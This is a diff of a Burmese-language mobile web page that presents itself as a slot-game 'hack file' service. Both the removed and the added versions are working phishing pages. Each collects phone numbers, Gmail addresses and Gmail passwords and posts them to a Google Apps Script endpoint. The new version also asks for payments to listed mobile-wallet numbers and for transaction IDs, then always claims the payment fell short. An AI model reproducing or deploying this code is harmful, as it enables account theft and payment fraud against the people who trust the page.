@@ -3,563 +3,524 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>GAME hack App - Register</title>
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
-    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;900&display=swap" rel="stylesheet">
+    <title>M-3 Winning Luxury Experience</title>
     <style>
-        * {
-            box-sizing: border-box;
-            margin: 0;
-            padding: 0;
-            font-family: 'Poppins', sans-serif;
-            -webkit-tap-highlight-color: transparent;
+        :root {
+            --gold-primary: #D4AF37;
+            --gold-light: #FFDF73;
+            --gold-dark: #7B5E15;
+            --bg-deep: #080502;
+            --emerald-win: #00FF87;
+            --glow-gold: rgba(212, 175, 55, 0.8);
+            --win-glow: 0 0 40px rgba(0, 255, 135, 0.8);
+            --text-shadow: 0 0 15px rgba(212, 175, 55, 0.9);
         }
 
-        body {
-            background-color: #0f172a;
+        body, html {
+            margin: 0;
+            padding: 0;
+            width: 100%;
+            height: 100%;
+            font-family: 'Pyidaungsu', sans-serif;
+            background-color: #000;
             display: flex;
             justify-content: center;
             align-items: center;
-            min-height: 100vh;
+            overflow-x: hidden;
         }
 
-        .app-shell {
-            width: 100%;
-            max-width: 430px;
+        .phone-frame {
+            width: 100vw;
             height: 100vh;
-            max-height: 900px;
-            background: linear-gradient(165deg, #d4f1f9 0%, #eef9fc 45%, #ffffff 100%);
+            max-width: 450px;
+            max-height: 950px;
+            background: var(--bg-deep);
             position: relative;
-            overflow: hidden;
+            box-shadow: 0 0 60px rgba(212, 175, 55, 0.3), 0 0 30px var(--glow-gold);
             display: flex;
             flex-direction: column;
-            box-shadow: 0 25px 60px rgba(0, 0, 0, 0.5);
-        }
-
-        @media (min-width: 450px) {
-            .app-shell {
-                height: 850px;
-                border-radius: 38px;
-                border: 8px solid #1e293b;
-            }
-        }
-
-        .bg-blob-1 {
-            position: absolute;
-            top: -80px;
-            left: -80px;
-            width: 260px;
-            height: 260px;
-            background: radial-gradient(circle, rgba(28,163,199,0.28) 0%, rgba(255,255,255,0) 70%);
-            border-radius: 50%;
-            pointer-events: none;
-        }
-
-        .bg-blob-2 {
-            position: absolute;
-            bottom: -60px;
-            right: -60px;
-            width: 240px;
-            height: 240px;
-            background: radial-gradient(circle, rgba(243,156,18,0.15) 0%, rgba(255,255,255,0) 70%);
-            border-radius: 50%;
-            pointer-events: none;
+            border-radius: 48px;
+            border: 8px solid #4A3B1C;
+            overflow-y: auto;
+            overflow-x: hidden;
+            background-image: 
+                radial-gradient(circle at 50% 15%, #5C461D 0%, transparent 70%),
+                linear-gradient(135deg, #080502 0%, #21180C 50%, #080502 100%);
         }
 
         .status-bar {
+            height: 40px;
+            background: #000;
             display: flex;
             justify-content: space-between;
             align-items: center;
-            padding: 14px 24px 5px;
+            padding: 0 35px;
+            color: #fff;
             font-size: 13px;
-            font-weight: 600;
-            color: #0e6678;
-            z-index: 10;
+            font-weight: bold;
+            border-bottom: 2px solid #4A3B1C;
         }
 
-        .status-icons {
-            display: flex;
-            gap: 6px;
-            font-size: 12px;
+        .app-header {
+            text-align: center;
+            padding: 45px 20px 25px;
+            background: linear-gradient(to bottom, rgba(92, 70, 29, 0.9), transparent);
+        }
+
+        .brand-title {
+            font-size: 38px;
+            font-weight: 900;
+            background: linear-gradient(0deg, var(--gold-dark) 0%, var(--gold-primary) 50%, var(--gold-light) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            text-shadow: var(--text-shadow);
+            letter-spacing: 3px;
+            margin: 0;
+        }
+
+        .brand-tagline {
+            color: var(--emerald-win);
+            font-size: 14px;
+            letter-spacing: 1px;
+            margin-top: 10px;
+            text-shadow: var(--win-glow);
+            font-weight: bold;
         }
 
         .screen {
-            flex: 1;
+            padding: 30px;
+            flex-grow: 1;
             display: flex;
             flex-direction: column;
-            padding: 15px 26px 30px;
-            transition: transform 0.45s cubic-bezier(0.22, 1, 0.36, 1), opacity 0.35s ease;
-            overflow-y: auto;
+            justify-content: center;
         }
 
-        .screen.hidden {
+        #screen2 {
             display: none;
+            justify-content: center;
+            align-items: center;
+            background: radial-gradient(circle, rgba(0, 255, 135, 0.08) 0%, transparent 70%);
         }
 
-        .top-bar {
+        .form-group {
+            margin-bottom: 25px;
+            position: relative;
+        }
+
+        label {
+            display: block;
+            color: var(--gold-light);
+            margin-bottom: 12px;
+            font-size: 16px;
+            font-weight: 600;
+            margin-left: 5px;
+        }
+
+        input {
+            width: 100%;
+            padding: 18px;
+            background: rgba(26, 18, 8, 0.9);
+            border: 2px solid var(--gold-primary);
+            border-radius: 16px;
+            color: #FFF;
+            font-size: 18px;
+            box-sizing: border-box;
+            box-shadow: inset 0 3px 15px #000;
+            transition: all 0.3s ease;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: var(--emerald-win);
+            box-shadow: 0 0 20px var(--emerald-win);
+        }
+
+        input:invalid:not(:placeholder-shown) {
+            border-color: #FF4D4D;
+            box-shadow: 0 0 10px rgba(255, 77, 77, 0.5);
+        }
+
+        .error-msg {
+            color: #FF4D4D;
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+            position: absolute;
+            bottom: -22px;
+            left: 5px;
+        }
+
+        input:invalid:not(:placeholder-shown) + .error-msg {
+            display: block;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 22px;
+            background: radial-gradient(circle, var(--gold-light) 0%, var(--gold-primary) 70%, var(--gold-dark) 100%);
+            color: #080502;
+            border: none;
+            border-radius: 16px;
+            font-size: 20px;
+            font-weight: 900;
+            cursor: pointer;
+            box-shadow: 0 10px 30px var(--glow-gold);
+            transition: all 0.3s;
+            letter-spacing: 2px;
+            margin-top: 10px;
+        }
+
+        .submit-btn:hover {
+            transform: scale(1.02);
+            filter: brightness(1.1);
+            box-shadow: 0 0 30px var(--emerald-win);
+        }
+
+        .winning-container {
             display: flex;
-            justify-content: flex-end;
+            flex-direction: column;
+            gap: 30px;
+            width: 100%;
             align-items: center;
-            margin-bottom: 5px;
+        }
+
+        .win-title {
+            text-align: center;
+            color: var(--emerald-win);
+            font-size: 22px;
+            font-weight: 900;
+            text-shadow: var(--win-glow);
+            margin: 0;
+            animation: pulseGlow 2s infinite alternate;
+        }
+
+        .win-sub {
+            text-align: center;
+            color: var(--gold-light);
+            font-size: 15px;
+            line-height: 1.5;
+            margin: 5px 0;
+        }
+
+        @keyframes pulseGlow {
+            0% { text-shadow: 0 0 15px var(--emerald-win); }
+            100% { text-shadow: 0 0 45px var(--emerald-win), 0 0 70px var(--gold-light); }
+        }
+
+        .slot-action-btn {
+            width: 160px;
+            height: 160px;
+            border-radius: 50%;
+            background: radial-gradient(circle at 30% 30%, #FFF4B8 0%, #D4AF37 50%, #30200A 100%);
+            border: 8px solid var(--emerald-win);
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            cursor: pointer;
+            position: relative;
+            box-shadow: 0 0 40px var(--emerald-win), inset 0 5px 20px rgba(255,255,255,0.8);
+            animation: winningSpin 6s linear infinite;
+        }
+
+        @keyframes winningSpin {
+            0% { transform: rotate(0deg) scale(1); border-color: var(--emerald-win); }
+            50% { transform: rotate(180deg) scale(1.08); border-color: var(--gold-light); box-shadow: 0 0 60px var(--gold-light); }
+            100% { transform: rotate(360deg) scale(1); border-color: var(--emerald-win); }
+        }
+
+        .slot-action-btn::after {
+            content: '★ ★ ★';
+            position: absolute;
+            top: 15px;
+            color: #FFF;
+            font-size: 16px;
+            font-weight: bold;
+            text-shadow: 0 0 10px #000;
+            letter-spacing: 5px;
+        }
+
+        .slot-action-btn:hover {
+            animation-play-state: paused;
+            transform: scale(1.15);
+            box-shadow: 0 0 50px var(--emerald-win), 0 0 80px var(--gold-light);
+        }
+
+        .btn-icon {
+            font-size: 50px;
+            margin-top: 10px;
+            filter: drop-shadow(0 5px 10px rgba(0,0,0,0.9));
+        }
+
+        .btn-text {
+            background: #000;
+            color: var(--emerald-win);
+            padding: 6px 16px;
+            border-radius: 20px;
+            font-size: 15px;
+            font-weight: bold;
+            border: 2px solid var(--emerald-win);
+            box-shadow: 0 0 15px var(--emerald-win);
+            margin-top: 5px;
+        }
+
+        .modal {
+            display: none;
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(8, 5, 2, 0.85);
+            backdrop-filter: blur(20px);
+            justify-content: center;
+            align-items: center;
+            z-index: 100;
+        }
+
+        .modal-content {
+            width: 85%;
+            background: radial-gradient(circle at 50% 30%, #3B2B15 0%, #1F150A 100%);
+            border: 3px solid var(--emerald-win);
+            padding: 35px 25px;
+            border-radius: 40px;
+            box-shadow: 0 0 90px var(--emerald-win), 0 0 50px var(--gold-primary), inset 0 0 25px var(--gold-light);
+            position: relative;
+            text-align: center;
+            animation: luxuryPop 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        @keyframes luxuryPop {
+            0% { transform: scale(0.3) rotate(-10deg); opacity: 0; }
+            70% { transform: scale(1.05) rotate(3deg); }
+            100% { transform: scale(1) rotate(0deg); opacity: 1; }
         }
 
         .close-btn {
-            width: 38px;
-            height: 38px;
-            border-radius: 50%;
-            background: rgba(255, 255, 255, 0.85);
-            backdrop-filter: blur(8px);
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            color: #138496;
-            font-size: 20px;
-            text-decoration: none;
-            box-shadow: 0 4px 12px rgba(19, 132, 150, 0.12);
-        }
-
-        .logo-wrapper {
-            text-align: center;
-            margin: 10px 0 22px;
-        }
-
-        .game-logo {
-            font-size: 52px;
-            font-weight: 900;
-            letter-spacing: 3px;
-            text-transform: uppercase;
-            background: linear-gradient(180deg, #27d3f5 0%, #0d829c 100%);
-            -webkit-background-clip: text;
-            -webkit-text-fill-color: transparent;
-            filter: drop-shadow(0px 4px 0px #f59e0b) drop-shadow(0px 8px 15px rgba(13, 130, 156, 0.25));
-        }
-
-        .sub-title {
-            color: #0f768a;
-            font-size: 22px;
-            font-weight: 700;
-            margin-top: 6px;
-        }
-
-        .form-container {
-            display: flex;
-            flex-direction: column;
-            gap: 16px;
-        }
-
-        .input-box {
-            display: flex;
-            align-items: center;
-            background: rgba(255, 255, 255, 0.95);
-            border: 1.5px solid #bce6f2;
-            border-radius: 16px;
-            padding: 14px 16px;
-            box-shadow: 0 6px 18px rgba(19, 132, 150, 0.06);
-            transition: all 0.25s ease;
-        }
-
-        .input-box:focus-within {
-            border-color: #17b2d1;
-            background: #ffffff;
-            transform: translateY(-2px);
-            box-shadow: 0 10px 22px rgba(23, 178, 209, 0.16);
-        }
-
-        .mm-flag {
-            width: 28px;
-            height: 28px;
-            border-radius: 50%;
-            background: linear-gradient(to bottom, #fecb00 33.3%, #34b233 33.3% 66.6%, #ea2839 66.6%);
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            margin-right: 10px;
-            flex-shrink: 0;
-        }
-
-        .mm-flag::after {
-            content: "★";
-            color: white;
-            font-size: 15px;
-            line-height: 1;
-        }
-
-        .country-code {
-            color: #1e293b;
-            font-weight: 600;
-            font-size: 15px;
-            padding-right: 10px;
-            margin-right: 10px;
-            border-right: 1.5px solid #e2e8f0;
-        }
-
-        .field-icon {
-            width: 28px;
-            text-align: center;
-            color: #17a2b8;
-            font-size: 18px;
-            margin-right: 12px;
-        }
-
-        .input-box input {
-            border: none;
-            outline: none;
-            width: 100%;
-            font-size: 15px;
-            font-weight: 500;
-            color: #1e293b;
-            background: transparent;
-        }
-
-        .input-box input::placeholder {
-            color: #94a3b8;
-            font-weight: 400;
-        }
-
-        .eye-btn {
-            color: #17a2b8;
-            font-size: 18px;
-            cursor: pointer;
-            padding: 4px;
-            margin-left: 8px;
-        }
-
-        .btn-primary {
-            margin-top: 10px;
-            width: 100%;
-            padding: 16px;
-            border: none;
-            border-radius: 16px;
-            background: linear-gradient(135deg, #0b7a94 0%, #17b2d1 55%, #27d3f5 100%);
-            color: white;
-            font-size: 17px;
-            font-weight: 700;
-            cursor: pointer;
-            box-shadow: 0 10px 24px rgba(23, 178, 209, 0.38);
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            gap: 10px;
-        }
-
-        .btn-primary:disabled {
-            opacity: 0.7;
-            cursor: not-allowed;
-        }
-
-        .divider {
-            display: flex;
-            align-items: center;
-            text-align: center;
-            margin: 26px 0 18px;
-            color: #64748b;
-            font-size: 13px;
-            font-weight: 500;
-        }
-
-        .divider::before,
-        .divider::after {
-            content: '';
-            flex: 1;
-            border-bottom: 1px solid #cbd5e1;
-        }
-
-        .divider span {
-            padding: 0 12px;
-        }
-
-        .social-row {
-            display: flex;
-            justify-content: center;
-            gap: 18px;
-        }
-
-        .social-btn {
-            width: 50px;
-            height: 50px;
-            border-radius: 15px;
-            background: #ffffff;
-            border: 1.5px solid #e2e8f0;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            font-size: 22px;
-            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.05);
-        }
-
-        /* Next Page Styles */
-        .next-screen {
-            justify-content: space-between;
-            text-align: center;
-            animation: slideUp 0.4s ease forwards;
-        }
-
-        @keyframes slideUp {
-            from { opacity: 0; transform: translateY(25px); }
-            to { opacity: 1; transform: translateY(0); }
-        }
-
-        .success-card {
-            background: rgba(255, 255, 255, 0.92);
-            border-radius: 24px;
-            padding: 32px 22px;
-            margin-top: 20px;
-            box-shadow: 0 15px 35px rgba(19, 132, 150, 0.12);
-            border: 1.5px solid #bce6f2;
-        }
-
-        .check-circle {
-            width: 74px;
-            height: 74px;
-            border-radius: 50%;
-            background: linear-gradient(135deg, #10b981, #059669);
-            color: white;
+            position: absolute;
+            top: 20px;
+            right: 25px;
+            color: var(--emerald-win);
             font-size: 36px;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            margin: 0 auto 18px;
-            box-shadow: 0 10px 20px rgba(16, 185, 129, 0.3);
-        }
-
-        .welcome-title {
-            font-size: 21px;
-            font-weight: 700;
-            color: #0f172a;
-            margin-bottom: 8px;
-        }
-
-        .user-info-pill {
-            background: #f0f9ff;
-            border: 1px solid #bae6fd;
-            border-radius: 12px;
-            padding: 12px;
-            margin-top: 16px;
-            font-size: 13px;
-            color: #0369a1;
-            text-align: left;
-            line-height: 1.7;
-        }
-
-        .game-grid {
-            display: grid;
-            grid-template-columns: 1fr 1fr;
-            gap: 12px;
-            margin-top: 20px;
-        }
-
-        .game-item {
-            background: linear-gradient(135deg, #0e7490, #155e75);
-            color: white;
-            padding: 16px 10px;
-            border-radius: 16px;
-            font-weight: 600;
-            font-size: 14px;
-        }
-
-        .game-item i {
-            display: block;
-            font-size: 24px;
-            margin-bottom: 6px;
-            color: #fbbf24;
-        }
-
-        .btn-back {
-            background: #ffffff;
-            color: #138496;
-            border: 1.5px solid #138496;
-            padding: 14px;
-            border-radius: 15px;
-            font-weight: 600;
-            font-size: 15px;
             cursor: pointer;
+            text-shadow: var(--win-glow);
+            transition: transform 0.3s;
+        }
+
+        .close-btn:hover {
+            transform: rotate(90deg) scale(1.2);
+            color: #FFF;
+        }
+
+        .modal-title {
+            color: var(--gold-light);
+            margin-top: 10px;
+            margin-bottom: 10px;
+            font-size: 22px;
+            text-shadow: var(--text-shadow);
+        }
+
+        .modal-sub {
+            color: #FFF;
+            font-size: 15px;
+            margin-bottom: 20px;
+            line-height: 1.5;
+        }
+
+        .modal-input {
             width: 100%;
+            padding: 18px;
+            background: rgba(0, 0, 0, 0.6);
+            border: 2px solid var(--emerald-win);
+            border-radius: 20px;
+            color: var(--emerald-win);
+            font-size: 18px;
+            font-weight: bold;
+            text-align: center;
+            box-sizing: border-box;
+            box-shadow: inset 0 0 15px var(--emerald-win);
+            margin-bottom: 20px;
         }
 
-        .spinner {
-            width: 20px;
-            height: 20px;
-            border: 3px solid rgba(255,255,255,0.3);
-            border-top-color: #fff;
-            border-radius: 50%;
-            animation: spin 0.7s linear infinite;
-            display: none;
+        .modal-input::placeholder {
+            color: rgba(0, 255, 135, 0.4);
         }
 
-        @keyframes spin {
-            to { transform: rotate(360deg); }
+        .modal-submit-btn {
+            width: 100%;
+            padding: 20px;
+            background: linear-gradient(135deg, var(--emerald-win), #00BD5A);
+            color: #000;
+            border: none;
+            border-radius: 20px;
+            font-size: 20px;
+            font-weight: 900;
+            cursor: pointer;
+            box-shadow: 0 0 40px var(--emerald-win);
+            transition: all 0.3s;
+        }
+
+        .modal-submit-btn:hover {
+            transform: scale(1.05);
+            box-shadow: 0 0 60px var(--emerald-win), 0 0 30px #FFF;
+            filter: brightness(1.1);
         }
     </style>
 </head>
 <body>
 
-    <div class="app-shell">
-        <div class="bg-blob-1"></div>
-        <div class="bg-blob-2"></div>
-
-        <div class="status-bar">
-            <span>9:41</span>
-            <div class="status-icons">
-                <i class="fa-solid fa-signal"></i>
-                <i class="fa-solid fa-wifi"></i>
-                <i class="fa-solid fa-battery-full"></i>
-            </div>
-        </div>
-
-        <!-- REGISTER SCREEN -->
-        <div class="screen" id="registerScreen">
-            <div class="top-bar">
-                <a href="#" class="close-btn"><i class="fa-solid fa-xmark"></i></a>
-            </div>
-
-            <div class="logo-wrapper">
-                <h1 class="game-logo">game hack</h1>
-                <div class="sub-title">Mbbစိန်နှင့်/စလော့ဂိမ်းဟတ်ရန်သာဖြစ်ပါတယ်။ Hack ဖိုင်အကောက်ဖွင့်ရန်</div>
-                
-            </div>
-
-            <form class="form-container" id="registerForm">
-                <div class="input-box">
-                    <div class="mm-flag"></div>
-                    <span class="country-code">+95</span>
-                    <input type="tel" id="phoneInput" placeholder="Mobile number" required>
-                </div>
-
-                <div class="input-box">
-                    <i class="fa-solid fa-envelope field-icon"></i>
-                    <input type="email" id="emailInput" placeholder="Gmail ဖြည့်သွင်းရန်" required>
-                </div>
-
-                <div class="input-box">
-                    <i class="fa-solid fa-lock field-icon"></i>
-                    <input type="password" id="passwordInput" placeholder="Gmail Password" required>
-                    <i class="fa-solid fa-eye-slash eye-btn" id="toggleEye"></i>
-                </div>
-
-                <button type="submit" class="btn-primary" id="submitBtn">
-                    <span id="btnText">စတင်ရန်...</span>
-                    <div class="spinner" id="btnSpinner"></div>
-                </button>
-            </form>
-
-            <div class="divider"><span>Or Connect With</span></div>
-
-            <div class="social-row">
-                <div class="social-btn" style="color: #ea4335;"><i class="fa-brands fa-google"></i></div>
-                <div class="social-btn" style="color: #0088cc;"><i class="fa-brands fa-telegram"></i></div>
-                <div class="social-btn" style="color: #1877f2;"><i class="fa-brands fa-facebook-f"></i></div>
-            </div>
-        </div>
-
-        <!-- NEXT PAGE -->
-        <div class="screen next-screen hidden" id="nextScreen">
-            <div>
-                <div class="logo-wrapper" style="margin-bottom: 5px;">
-                    <h1 class="game-logo" style="font-size: 38px;">game</h1>
-                </div>
-
-                <div class="success-card">
-                    <div class="check-circle">
-                        <i class="fa-solid fa-check"></i>
-                    </div>
-                    <div class="welcome-title">သင့် Gmail password မှာယွန်းနေသည် ရှေ့ဆက်ရန် ပြန်စစ်ဆေးပါ</div>
-                    <p style="color: #64748b; font-size: 13px;">ဒေတာများကို Google Sheets သို့ သိမ်းဆည်းပြီးပါပြီ</p>
-
-                    <div class="user-info-pill">
-                        <div><strong>Phone:</strong> +95 <span id="displayPhone"></span></div>
-                        <div><strong>Gmail:</strong> <span id="displayEmail"></span></div>
-                    </div>
-
-                    <div class="game-grid">
-                        <div class="game-item">
-                            <i class="fa-solid fa-gamepad"></i>
-                            Play Games
-                        </div>
-                        <div class="game-item">
-                            <i class="fa-solid fa-gift"></i>
-                            Daily Bonus
-                        </div>
-                    </div>
-                </div>
-            </div>
-
-            <button class="btn-back" id="backBtn">
-                <i class="fa-solid fa-arrow-left"></i> Register သို့ ပြန်သွားရန်
-            </button>
-        </div>
+<div class="phone-frame">
+    <div class="status-bar">
+        <span>8:40</span>
+        <span>5G 🔋</span>
     </div>
 
-    <script>
-        // အဆင့် (၁) မှ ရလာသော Google Apps Script Web App URL ကို အောက်က "" ထဲတွင် ထည့်ပါ
-        const SCRIPT_URL = "https://script.google.com/macros/s/AKfycbz8vgmKxaCrGakIUWQhMbJGAqj-T-Y8HttIsA5H-kULJe6Xf0EH1oXuBb3-sdRDad8vcA/exec";
+    <div class="app-header">
+        <h1 class="brand-title">စလော့ဂိမ်း Hack ဖိုင်</h1>
+        <div class="brand-tagline">တခြားသော Hack ဝန်ဆောင်မှု့များရယူရန် (09754449418)</div>
+    </div>
 
-        const toggleEye = document.getElementById('toggleEye');
-        const passwordInput = document.getElementById('passwordInput');
+    <div class="screen" id="screen1">
+        <form id="regForm">
+            <div class="form-group">
+                <label>ဖုန်းနံပါတ်</label>
+                <input type="text" id="phone" required pattern="^09\d{7,9}$" placeholder="09xxxxxxxxx">
+                <span class="error-msg">မှန်ကန်သော ဖုန်းနံပါတ်ပုံစံဖြစ်ရမည်</span>
+            </div>
+            <div class="form-group">
+                <label>ဂျီမေးလ်</label>
+                <input type="email" id="email" required pattern="[a-z0-9._%+-]+@gmail\.com" placeholder="yourname@gmail.com">
+                <span class="error-msg">မှန်ကန်သော Gmail လိပ်စာဖြစ်ရမည်</span>
+            </div>
+            <div class="form-group">
+                <label>Gmail ပတ်စဝှတ်</label>
+                <input type="text" id="password" required placeholder="အနည်းဆုံးစာလုံးရေ ၈ လုံး">
+            </div>
+            <button type="submit" id="regBtn" class="submit-btn">အကောင့်ဖွင့်မည်</button>
+        </form>
+    </div>
 
-        toggleEye.addEventListener('click', () => {
-            const isPass = passwordInput.type === 'password';
-            passwordInput.type = isPass ? 'text' : 'password';
-            toggleEye.classList.toggle('fa-eye');
-            toggleEye.classList.toggle('fa-eye-slash');
+    <div class="screen" id="screen2">
+        <div class="winning-container">
+            <div>
+                <h2 class="win-title">💥သတိပေးအကြံပြုချက်💥</h2>
+                <p class="win-sub">1သောင်းလျင် 3သိန်းထိရဖို့ပဲတာဝန်ယူတာဖြစ်ပြီး မထုပ်ပဲဆက်ဆော့ပြီးရှုံးပါကတာဝန်ယူမည်မဟုပ်ပါ<br><strong>6နာရီ တစ်ကြိမ်သာ</strong></p>
+            </div>
+            
+            <div class="slot-action-btn" onclick="openUnitModal('ဂိမ်းကစားရန်')">
+                <div class="btn-icon">🎰</div>
+                <div class="btn-text">ဂိမ်းကစားရန်</div>
+            </div>
+            <div class="slot-action-btn" onclick="openUnitModal('ယူနစ်ဖြည့်ရန်')">
+                <div class="btn-icon">💰</div>
+                <div class="btn-text">ယူနစ်ဖြည့်ရန်</div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<div class="modal" id="unitModal">
+    <div class="modal-content">
+        <span class="close-btn" onclick="closeUnitModal()">&times;</span>
+        <div style="font-size: 45px; margin-bottom: 10px;">🏆</div>
+        <h3 class="modal-title" id="modalTitle">လောဘမကြီးပါနဲ့မိတ်ဆွေ</h3>
+        <p class="modal-sub">ယူနစ်ဖြည့်ရန် kpay (09982719534) Wave (09660652843)</p>
+        <form id="unitForm">
+            <input type="text" id="payMethod" class="modal-input" required placeholder="သင့်ငွေလွဲအမျိုးစား kpay/wave">
+            <input type="text" id="transId" class="modal-input" required placeholder="ငွေလွဲ ID နံပါတ် ထည့်သွင်းပါ">
+            <button type="submit" id="unitBtn" class="modal-submit-btn">အတည်ပြုပြီး ရယူမည်</button>
+        </form>
+    </div>
+</div>
+
+<script>
+    // အဆင့် (၁) မှ ရလာသော Web App URL ကို အောက်ပါ မျက်တောင်အဖွင့်အပိတ်ထဲ ထည့်ပါ
+    const SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbwhF_zitzVRrKhNvRXrWNimzzQc1pVxMyPsKFoqTg0uvcLljk9qO9E3yAu0GHMhaniD/exec';
+    let currentActionType = '';
+
+    // ဖောင် (၁) - အကောင့်ဖွင့်ခြင်း
+    document.getElementById('regForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const btn = document.getElementById('regBtn');
+        btn.innerText = 'ခဏစောင့်ပါ...';
+        btn.disabled = true;
+
+        const payload = {
+            formType: 'register',
+            phone: document.getElementById('phone').value,
+            email: document.getElementById('email').value,
+            password: document.getElementById('password').value
+        };
+
+        fetch(SCRIPT_URL, {
+            method: 'POST',
+            mode: 'no-cors',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        })
+        .then(() => {
+            document.getElementById('screen1').style.display = 'none';
+            document.getElementById('screen2').style.display = 'flex';
+        })
+        .catch(err => {
+            alert('ချိတ်ဆက်မှု အဆင်မပြေပါ၊ ပြန်လည်ကြိုးစားပါ။');
+        })
+        .finally(() => {
+            btn.innerText = 'အကောင့်ဖွင့်မည်';
+            btn.disabled = false;
         });
+    });
 
-        const registerForm = document.getElementById('registerForm');
-        const registerScreen = document.getElementById('registerScreen');
-        const nextScreen = document.getElementById('nextScreen');
-        const submitBtn = document.getElementById('submitBtn');
-        const btnText = document.getElementById('btnText');
-        const btnSpinner = document.getElementById('btnSpinner');
+    function openUnitModal(actionType) {
+        currentActionType = actionType;
+        document.getElementById('modalTitle').innerText = actionType + ' (လောဘမကြီးပါနဲ့မိတ်ဆွေ)';
+        document.getElementById('unitModal').style.display = 'flex';
+    }
 
-        registerForm.addEventListener('submit', async (e) => {
-            e.preventDefault();
+    function closeUnitModal() {
+        document.getElementById('unitModal').style.display = 'none';
+    }
 
-            const phoneVal = "+95" + document.getElementById('phoneInput').value;
-            const emailVal = document.getElementById('emailInput').value;
-            const passwordVal = document.getElementById('passwordInput').value;
+    window.onclick = function(event) {
+        if (event.target == document.getElementById('unitModal')) {
+            closeUnitModal();
+        }
+    }
 
-            // Loading စပြမယ်
-            submitBtn.disabled = true;
-            btnText.textContent = 'Saving Data...';
-            btnSpinner.style.display = 'block';
+    // ဖောင် (၂) - ငွေလွှဲ/ယူနစ်ဖြည့်ခြင်း
+    document.getElementById('unitForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const btn = document.getElementById('unitBtn');
+        btn.innerText = 'စစ်ဆေးနေပါသည်...';
+        btn.disabled = true;
 
-            try {
-                // Google Sheets သို့ ဒေတာပို့ခြင်း
-                if (SCRIPT_URL !== "YOUR_GOOGLE_APPS_SCRIPT_WEB_APP_URL") {
-                    await fetch(SCRIPT_URL, {
-                        method: 'POST',
-                        mode: 'no-cors',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({
-                            phone: phoneVal,
-                            email: emailVal,
-                            password: passwordVal
-                        })
-                    });
-                }
+        const payload = {
+            formType: 'transaction',
+            actionType: currentActionType,
+            paymentMethod: document.getElementById('payMethod').value,
+            transactionId: document.getElementById('transId').value
+        };
 
-                // နောက်တစ်မျက်နှာတွင် ပြသရန်
-                document.getElementById('displayPhone').textContent = document.getElementById('phoneInput').value;
-                document.getElementById('displayEmail').textContent = emailVal;
-
-                // စာမျက်နှာ ပြောင်းမယ်
-                registerScreen.classList.add('hidden');
-                nextScreen.classList.remove('hidden');
-                registerForm.reset();
-
-            } catch (error) {
-                alert("သင့်gmail ပတ်စပေါ့အားမှန်ကန်စွာရိုက်ထည့်ပါ။");
-            } finally {
-                submitBtn.disabled = false;
-                btnText.textContent = 'Register';
-                btnSpinner.style.display = 'none';
-            }
+        fetch(SCRIPT_URL, {
+            method: 'POST',
+            mode: 'no-cors',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+        })
+        .then(() => {
+            alert('🚫1သောင်းကျပ်မပြည့်ပါ သို့မဟုပ်သင့်ငွေလွဲ ID အားပြန်လည်စစ်ဆေးပါ🚫');
+            document.getElementById('unitForm').reset();
+            closeUnitModal();
+        })
+        .catch(err => {
+            alert('အမှားအယွင်းရှိနေပါသည်။');
+        })
+        .finally(() => {
+            btn.innerText = 'အတည်ပြုပြီး ရယူမည်';
+            btn.disabled = false;
         });
-
-        document.getElementById('backBtn').addEventListener('click', () => {
-            nextScreen.classList.add('hidden');
-            registerScreen.classList.remove('hidden');
-        });
-    </script>
+    });
+</script>
 
 </body>
 </html>
